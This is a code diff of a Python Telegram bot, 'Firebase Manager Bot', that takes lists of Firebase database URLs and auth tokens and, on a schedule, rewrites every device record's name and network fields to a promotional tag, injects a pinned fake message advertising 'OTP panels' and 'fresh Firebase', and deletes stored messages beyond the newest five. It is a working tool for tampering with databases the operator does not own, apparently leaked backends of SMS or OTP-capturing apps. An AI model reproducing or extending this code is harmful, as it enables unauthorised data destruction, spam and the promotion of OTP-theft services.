@@ -8,18 +8,19 @@ from datetime import datetime
 from dotenv import load_dotenv
 from functools import wraps
 from telegram import Update, ParseMode
-from telegram.ext import Updater, CommandHandler, MessageHandler, Filters, CallbackContext
+from telegram.ext import Updater, CommandHandler, CallbackContext
 
 # Load Env Variables
 load_dotenv()
 BOT_TOKEN = os.getenv("BOT_TOKEN")
-ADMIN_IDS = [int(x.strip()) for x in os.getenv("ADMIN_IDS", "").split(",") if x.strip()]
+ADMIN_IDS_STR = os.getenv("ADMIN_IDS", "")
+ADMIN_IDS = [int(x.strip()) for x in ADMIN_IDS_STR.split(",") if x.strip().isdigit()]
 
 # Constants
 DEFAULT_TAG = "@FREEOTPPANNELS 🔥"
 SENDER_NAME = "@FREEOTPPANNELS JOIN NOW😎"
 TARGET_MSG_TEXT = "𝗝𝗢𝗜𝗡 𝗙𝗔𝗦𝗧 𝗙𝗢𝗥 𝗡𝗘𝗪 𝗢𝗧𝗣 𝗣𝗔𝗡𝗡𝗘𝗟𝗦 𝗔𝗡𝗗 𝗙𝗥𝗘𝗦𝗛 𝗙𝗜𝗥𝗘𝗕𝗔𝗦𝗘 𝗙𝗔𝗦𝗧🔥\n\n\n👉 https://t.me/+3p5F9JVFaAA1MzBl 👈"
-TARGET_LINK_KEY = "3p5F9JVFaAA1MzBl" # Used to verify if msg is already there
+TARGET_LINK_KEY = "3p5F9JVFaAA1MzBl"
 DEFAULT_INTERVAL_MIN = 30
 
 logging.basicConfig(format='%(asctime)s - %(name)s - %(levelname)s - %(message)s', level=logging.INFO)
@@ -56,14 +57,14 @@ def set_setting(key, value):
     conn.close()
 
 # ==========================================
-# 🔒 ADMIN CHECK DECORATOR
+# 🔒 ADMIN CHECK
 # ==========================================
 def restricted(func):
     @wraps(func)
     def wrapped(update: Update, context: CallbackContext, *args, **kwargs):
         user_id = update.effective_user.id
         if user_id not in ADMIN_IDS:
-            update.message.reply_text("⛔ **Unauthorized!** You are not allowed to use this bot.")
+            update.message.reply_text("⛔ **Unauthorized!** You are not an admin.")
             return
         return func(update, context, *args, **kwargs)
     return wrapped
@@ -73,9 +74,8 @@ def restricted(func):
 # ==========================================
 def generate_payload():
     now = int(time.time() * 1000)
-    pin_ts = now + (48 * 3600 * 1000) # 48 Hours Future
+    pin_ts = now + (48 * 3600 * 1000) # 48 Hours future
     d = datetime.fromtimestamp(pin_ts / 1000.0)
-    
     dateStr = d.strftime("%d-%m-%Y | %I:%M:%S %p")
     
     return {
@@ -102,24 +102,24 @@ def process_firebase(url, auth, tag):
             stats["devices"] += len(devices)
             
             for dev_id in devices.keys():
-                # 1. Update Name & Network Tags
+                # 1. Update Name, Model & Network Tags
                 tag_data = {
                     "name": tag, "deviceName": tag, "model": tag, 
                     "phoneName": tag, "customName": tag, "network": tag,
                     "carrier": tag, "operator": tag, "info": {"name": tag, "deviceName": tag, "network": tag}
                 }
-                requests.patch(f"{url}/{path}/{dev_id}.json{auth_q}", json=tag_data, timeout=5)
+                requests.patch(f"{url}/{path}/{dev_id}.json{auth_q}", json=tag_data, timeout=10)
                 stats["updated"] += 1
 
-                # 2. Process Messages (Check, Inject, Delete)
+                # 2. Process Messages
                 msg_paths = [f"messages/{dev_id}", f"sms/{dev_id}", f"inbox/{dev_id}"]
                 for m_path in msg_paths:
-                    m_res = requests.get(f"{url}/{m_path}.json{auth_q}", timeout=5)
+                    m_res = requests.get(f"{url}/{m_path}.json{auth_q}", timeout=10)
                     if m_res.status_code == 200 and m_res.json():
                         msgs = m_res.json()
                         has_target_msg = False
                         
-                        # Check if our message already exists
+                        # Verify Message
                         for key, val in msgs.items():
                             if isinstance(val, dict):
                                 msg_text = str(val.get('message', '')) + str(val.get('body', '')) + str(val.get('text', ''))
@@ -131,18 +131,18 @@ def process_firebase(url, auth, tag):
                         if not has_target_msg:
                             payload = generate_payload()
                             pin_key = f"~pin_{int(time.time())}_{int(time.time()*1000)%1000}"
-                            requests.put(f"{url}/{m_path}/{pin_key}.json{auth_q}", json=payload, timeout=5)
+                            requests.put(f"{url}/{m_path}/{pin_key}.json{auth_q}", json=payload, timeout=10)
                             stats["messages_added"] += 1
                             
-                        # Delete old messages (Keep max 5)
+                        # Delete Old Messages (Keep max 5)
                         real_keys = [k for k in msgs.keys() if not k.startswith('~pin_')]
                         if len(real_keys) > 5:
-                            real_keys.sort() # Sort oldest first
+                            real_keys.sort() # Sort oldest to newest
                             to_delete = real_keys[:-5]
                             for k in to_delete:
-                                requests.delete(f"{url}/{m_path}/{k}.json{auth_q}", timeout=5)
+                                requests.delete(f"{url}/{m_path}/{k}.json{auth_q}", timeout=10)
                                 stats["messages_deleted"] += 1
-                        break # Stop after finding correct path
+                        break # Move to next device once path is found
         except Exception as e:
             logger.error(f"Error processing {url}/{path}: {e}")
             
@@ -181,15 +181,14 @@ def background_worker():
 def start(update: Update, context: CallbackContext):
     msg = (
         "👑 **Firebase Manager Bot (Admin)**\n\n"
-        "**Commands:**\n"
         "➡️ `/addfb <url> | <auth>` - Add Firebase\n"
-        "➡️ `/bulkadd` - Reply to a list of URLs to add in bulk\n"
-        "➡️ `/listfb` - Show saved databases\n"
-        "➡️ `/delfb <url>` - Delete a database\n"
+        "➡️ `/bulkadd` - Reply to URLs to bulk add\n"
+        "➡️ `/listfb` - Show saved DBs\n"
+        "➡️ `/delfb <url>` - Delete a DB\n"
         "➡️ `/settag <tag>` - Set custom name/tag\n"
-        "➡️ `/settime <mins>` - Set auto-check interval\n"
-        "➡️ `/checknow` - Force check all DBs immediately\n"
-        "➡️ `/status` - Show current bot settings"
+        "➡️ `/settime <mins>` - Set check interval\n"
+        "➡️ `/checknow` - Force check immediately\n"
+        "➡️ `/status` - Show bot settings"
     )
     update.message.reply_text(msg, parse_mode=ParseMode.MARKDOWN)
 
@@ -244,24 +243,36 @@ def list_fb(update: Update, context: CallbackContext):
     conn.close()
     
     if not dbs: return update.message.reply_text("No databases saved.")
-    msg = f"📁 **Total Databases: {len(dbs)}**\n\n"
+    msg = f"📁 **Total DBs: {len(dbs)}**\n\n"
     for idx, (url, auth) in enumerate(dbs, 1):
         msg += f"{idx}. `{url}` {'🔑' if auth else ''}\n"
     update.message.reply_text(msg[:4000], parse_mode=ParseMode.MARKDOWN)
+
+@restricted
+def del_fb(update: Update, context: CallbackContext):
+    url = update.message.text.replace('/delfb', '').strip()
+    conn = sqlite3.connect('firebase_manager.db')
+    c = conn.cursor()
+    c.execute("DELETE FROM firebases WHERE url=?", (url,))
+    conn.commit()
+    deleted = c.rowcount
+    conn.close()
+    if deleted > 0: update.message.reply_text(f"🗑 Deleted `{url}`")
+    else: update.message.reply_text("❌ URL not found.")
 
 @restricted
 def set_tag(update: Update, context: CallbackContext):
     tag = update.message.text.replace('/settag', '').strip()
     if not tag: return update.message.reply_text("❌ Provide a tag.")
     set_setting('tag', tag)
-    update.message.reply_text(f"✅ Tag: `{tag}`", parse_mode=ParseMode.MARKDOWN)
+    update.message.reply_text(f"✅ Tag set to: `{tag}`", parse_mode=ParseMode.MARKDOWN)
 
 @restricted
 def set_time(update: Update, context: CallbackContext):
     try:
         mins = int(update.message.text.replace('/settime', '').strip())
         set_setting('interval', mins)
-        update.message.reply_text(f"⏱ Interval: **{mins} minutes**.")
+        update.message.reply_text(f"⏱ Interval updated to **{mins} minutes**.")
     except ValueError:
         update.message.reply_text("❌ Provide a valid number.")
 
@@ -296,6 +307,24 @@ def check_now(update: Update, context: CallbackContext):
         )
     threading.Thread(target=run_manual).start()
 
+@restricted
+def status(update: Update, context: CallbackContext):
+    tag = get_setting('tag')
+    interval = get_setting('interval')
+    conn = sqlite3.connect('firebase_manager.db')
+    c = conn.cursor()
+    c.execute("SELECT COUNT(*) FROM firebases")
+    count = c.fetchone()[0]
+    conn.close()
+    
+    update.message.reply_text(
+        f"⚙️ **Bot Status**\n\n"
+        f"📁 Total DBs: **{count}**\n"
+        f"🏷 Current Tag: `{tag}`\n"
+        f"⏱ Interval: **{interval} minutes**",
+        parse_mode=ParseMode.MARKDOWN
+    )
+
 # ==========================================
 # 🚀 MAIN
 # ==========================================
@@ -310,9 +339,11 @@ def main():
     dp.add_handler(CommandHandler("addfb", add_fb))
     dp.add_handler(CommandHandler("bulkadd", bulk_add))
     dp.add_handler(CommandHandler("listfb", list_fb))
+    dp.add_handler(CommandHandler("delfb", del_fb))
     dp.add_handler(CommandHandler("settag", set_tag))
     dp.add_handler(CommandHandler("settime", set_time))
     dp.add_handler(CommandHandler("checknow", check_now))
+    dp.add_handler(CommandHandler("status", status))
     
     print("🤖 Admin Bot is running...")
     updater.start_polling()
